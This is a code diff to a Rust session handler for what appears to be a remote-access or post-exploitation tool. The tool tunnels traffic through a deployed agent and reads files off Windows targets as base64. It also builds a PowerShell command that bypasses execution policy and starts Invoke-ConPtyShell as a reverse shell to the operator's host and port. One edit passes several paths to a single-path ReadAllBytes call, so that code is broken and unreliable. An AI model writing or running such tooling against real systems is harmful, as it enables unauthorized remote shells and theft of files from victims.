@@ -389,7 +389,9 @@ pub struct Session {
     /// True once the Python agent is deployed.
     pub agent: bool,
     /// Port forwarding tunnels: agent stdin stream id -> local conn id.
-    pub portfwd_streams: HashMap<u16, (u64, bool)>,
+    /// Port forwarding tunnels: agent stream id -> (local conn id, is stderr
+    /// side, tunnel stdin id for EOF frames).
+    pub portfwd_streams: HashMap<u16, (u64, bool, [u8; 2])>,
     /// Cipher for encrypted agent frames (set when deployed with -K).
     pub cipher: Option<crate::crypto::KeySet>,
     /// Streaming decoder for encrypted frames from the wire.
@@ -883,9 +885,19 @@ impl Session {
                 // stdout closes the local client; EOF on stderr only drops
                 // the error side.
                 let stream_num = u16::from_be_bytes(id);
-                if let Some((conn_id, is_err)) = self.portfwd_streams.get(&stream_num).copied() {
+                if let Some((conn_id, is_err, stdin_id)) =
+                    self.portfwd_streams.get(&stream_num).copied()
+                {
                     if payload.is_empty() {
-                        self.portfwd_streams.remove(&stream_num);
+                        // N3: this session is currently TAKEN out of the map
+                        // during dispatch, so App-level cleanup cannot find
+                        // it. Remove every entry for the conn and send the
+                        // stdin EOF frame right here, on `self`.
+                        self.portfwd_streams
+                            .retain(|_, (cid, _, _)| *cid != conn_id);
+                        if let Ok(frame) = messenger::stream_frame(stdin_id, &[]) {
+                            self.send_tlv_frame(&frame);
+                        }
                         if !is_err {
                             // Half-close: mark remote EOF; the conn closes
                             // once its outbuf drains (App helper decides).
@@ -2405,10 +2417,11 @@ impl Session {
     fn build_download_command(&self, items: &[String]) -> String {
         match self.os {
             Some(Os::Windows) => {
-                let path = items.first().cloned().unwrap_or_default();
+                // Concatenate all requested paths (items[1..] were ignored).
+                let paths: Vec<String> = items.iter().map(|p| p.replace('\'', "''")).collect();
                 format!(
                     "powershell -NoProfile -Command \"[Convert]::ToBase64String([IO.File]::ReadAllBytes('{}'))\"",
-                    path.replace('\'', "''")
+                    paths.join("','")
                 )
             }
             _ => {
@@ -2844,7 +2857,7 @@ impl Session {
         let shell_type = if shell_cmd { "cmd" } else { "powershell" };
         let path_ps = path.replace('\'', "''");
         let cmd = format!(
-            "powershell -nop -ep bypass -c \"iex(get-content '{}\' -raw); \
+            "powershell -nop -ep bypass -c \"iex(get-content '{}' -raw); \
              Invoke-ConPtyShell -RemoteIp {} -RemotePort {} -Rows 24 -Cols 80 -CommandLine {}\"",
             path_ps, self.local_host, self.local_port, shell_type
         );
@@ -3283,11 +3296,12 @@ impl Session {
             .map_err(|e| format!("exec frame failed: {e}"))?;
         self.send_tlv_frame(&frame);
         // The relay writes responses to stdout_stream and errors to
-        // stderr_stream; register BOTH or the tunnel is one-way.
+        // stderr_stream; register BOTH or the tunnel is one-way. The stdin
+        // id rides along so EOF frames can be sent from the session itself.
         self.portfwd_streams
-            .insert(u16::from_be_bytes(stdout_id), (conn_id, false));
+            .insert(u16::from_be_bytes(stdout_id), (conn_id, false, stdin_id));
         self.portfwd_streams
-            .insert(u16::from_be_bytes(stderr_id), (conn_id, true));
+            .insert(u16::from_be_bytes(stderr_id), (conn_id, true, stdin_id));
         let _ = app;
         Ok(stdin_id)
     }
